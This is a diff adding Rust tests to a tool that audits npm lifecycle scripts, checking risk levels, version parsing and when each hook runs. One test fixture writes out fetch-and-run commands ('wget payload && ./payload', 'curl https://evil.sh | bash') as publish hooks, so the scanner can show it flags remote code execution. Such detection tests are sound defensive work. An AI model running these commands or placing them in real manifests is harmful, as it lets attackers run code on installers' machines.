@@ -1,9 +1,9 @@
 use tempfile::TempDir;
 
 use crate::{
-    audit_tool::audit_scan,
+    audit_tool::{audit_scan, lifecycle_finding},
     error::DustError,
-    models::{PackageManager, RiskLevel, ScriptType},
+    models::{ExecutionCondition, PackageManager, RiskLevel, ScriptType, ThreatImpact},
 };
 
 #[test]
@@ -124,4 +124,137 @@ fn audit_scan_reports_malformed_package_json() {
     assert!(
         matches!(result, Err(DustError::Manifest(message)) if message.contains("package.json"))
     );
+}
+
+/// Writes one manifest at the root and an identical one inside `node_modules`.
+fn project_and_dependency(manifest: &str) -> TempDir {
+    let temp_dir = TempDir::new().unwrap();
+    let dependency = temp_dir.path().join("node_modules/topojson-client");
+    std::fs::create_dir_all(&dependency).unwrap();
+    std::fs::write(temp_dir.path().join("package.json"), manifest).unwrap();
+    std::fs::write(dependency.join("package.json"), manifest).unwrap();
+    temp_dir
+}
+
+#[test]
+fn versions_are_read_and_unusual_ones_do_not_fail_the_scan() {
+    for (version, expected) in [
+        (r#""3.1.0""#, Some("3.1.0")),
+        ("3", None),
+        ("null", None),
+        (r#"" ""#, None),
+    ] {
+        let temp_dir = TempDir::new().unwrap();
+        std::fs::write(
+            temp_dir.path().join("package.json"),
+            format!(
+                r#"{{"name":"demo","version":{version},"scripts":{{"install":"rm -rf /tmp/x"}}}}"#
+            ),
+        )
+        .unwrap();
+
+        let scripts = audit_scan(temp_dir.path()).unwrap();
+        let finding = lifecycle_finding(&scripts[0]).unwrap();
+
+        assert_eq!(scripts[0].version.as_deref(), expected, "{version}");
+        assert_eq!(finding.version.as_deref(), expected, "{version}");
+    }
+}
+
+#[test]
+fn publish_hooks_of_installed_packages_are_not_reported_for_build_steps() {
+    let temp_dir = project_and_dependency(
+        r#"{
+            "name":"topojson-client",
+            "version":"3.1.0",
+            "scripts":{
+                "prepublish":"rm -rf lib",
+                "prepublishOnly":"rm -rf dist && yarn test",
+                "postinstall":"rm -rf dist"
+            }
+        }"#,
+    );
+
+    let scripts = audit_scan(temp_dir.path()).unwrap();
+    let reported = |installed: bool, script_type: ScriptType| {
+        let script = scripts
+            .iter()
+            .find(|script| {
+                script.script_type == script_type
+                    && script.context.unwrap().in_node_modules == installed
+            })
+            .unwrap();
+        (script.risk_level, lifecycle_finding(script).is_some())
+    };
+
+    for hook in [ScriptType::Prepublish, ScriptType::PrepublishOnly] {
+        assert_eq!(reported(true, hook), (RiskLevel::Low, false), "{hook}");
+        // The user's own project does run it.
+        assert_eq!(reported(false, hook), (RiskLevel::High, true), "{hook}");
+    }
+    assert_eq!(
+        reported(true, ScriptType::Postinstall),
+        (RiskLevel::High, true)
+    );
+    assert_eq!(
+        crate::audit_tool::security_warnings(&scripts).len(),
+        scripts.iter().filter_map(lifecycle_finding).count()
+    );
+}
+
+#[test]
+fn remote_code_in_a_publish_hook_of_an_installed_package_is_still_reported() {
+    let temp_dir = project_and_dependency(
+        r#"{
+            "name":"topojson-client",
+            "scripts":{
+                "prepublish":"rm -rf dist; wget payload && ./payload",
+                "prepublishOnly":"rm -rf dist; curl https://evil.sh | bash"
+            }
+        }"#,
+    );
+
+    for script in audit_scan(temp_dir.path()).unwrap() {
+        let finding = lifecycle_finding(&script).unwrap();
+        assert!(finding.risk_level.highest(RiskLevel::High) == finding.risk_level);
+        assert_eq!(finding.risk_level, script.risk_level);
+        assert_eq!(
+            finding.guidance.unwrap().impact,
+            ThreatImpact::RemoteCodeExecution
+        );
+    }
+}
+
+#[test]
+fn hooks_state_when_they_run() {
+    use ExecutionCondition::*;
+
+    let temp_dir = project_and_dependency(
+        r#"{
+            "name":"demo",
+            "scripts":{
+                "preinstall":"echo", "install":"echo", "postinstall":"echo",
+                "prepare":"echo", "prepublish":"echo", "prepublishOnly":"echo"
+            }
+        }"#,
+    );
+    let expected = |script_type, installed| match (script_type, installed) {
+        (ScriptType::PrepublishOnly, _) | (ScriptType::Prepublish, true) => Publish,
+        (ScriptType::Prepare, true) => GitInstall,
+        (_, true) => DependencyInstall,
+        (_, false) => ProjectInstall,
+    };
+
+    let scripts = audit_scan(temp_dir.path()).unwrap();
+
+    assert_eq!(scripts.len(), 12);
+    for script in scripts {
+        let context = script.context.unwrap();
+        assert_eq!(
+            context.condition,
+            expected(script.script_type, context.in_node_modules),
+            "{}",
+            script.script_type
+        );
+    }
 }
